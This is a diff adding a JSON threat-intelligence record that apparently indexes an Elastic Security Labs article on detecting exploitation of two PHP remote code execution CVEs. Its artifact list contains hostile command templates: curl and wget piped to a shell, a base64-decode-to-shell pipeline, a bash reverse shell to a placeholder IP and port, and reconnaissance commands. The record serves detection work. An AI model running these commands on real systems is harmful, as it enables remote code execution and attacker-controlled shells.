@@ -1,0 +1,71 @@
+{
+ "id": "2026-10-20-elastic-labs-php2shell-assessing-elastic-detection-coverage-relevant-to-cve",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "php2shell: Assessing Elastic detection coverage relevant to CVE-2026-109618 and CVE-2026-109619",
+ "url": "https://www.elastic.co/security-labs/threat-command/php2shell-php-rce-detection",
+ "published": "2026-10-20",
+ "summary": "CVE-2026-109618 and CVE-2026-109619 are critical PHP core RCE flaws that leaked ahead of disclosure. We cover what is verified, why exploitation converges on a web server spawning a shell, and the Elastic detections developed to catch this behavior.",
+ "techniques": [
+  "T1190",
+  "T1059",
+  "T1505.003"
+ ],
+ "cves": [
+  "CVE-2026-109618",
+  "CVE-2026-109619"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "cat /etc/os-release",
+   "program": "cat",
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "curl http(s)://... | bash",
+   "program": "curl",
+   "truncated": true,
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "wget -qO- http(s)://... | sh",
+   "program": "wget",
+   "truncated": true,
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo <b64> | base64 -d | sh",
+   "program": "echo",
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "bash -i >& /dev/tcp/<ip>/<port> 0>&1",
+   "program": "bash",
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sh -c -- id; whoami; hostname",
+   "program": "sh",
+   "section": "Why php2shell exploitation likely looks like every other PHP RCE"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/var/tmp",
+   "section": "Child execution: the web server spawns a non-shell child"
+  }
+ ]
+}
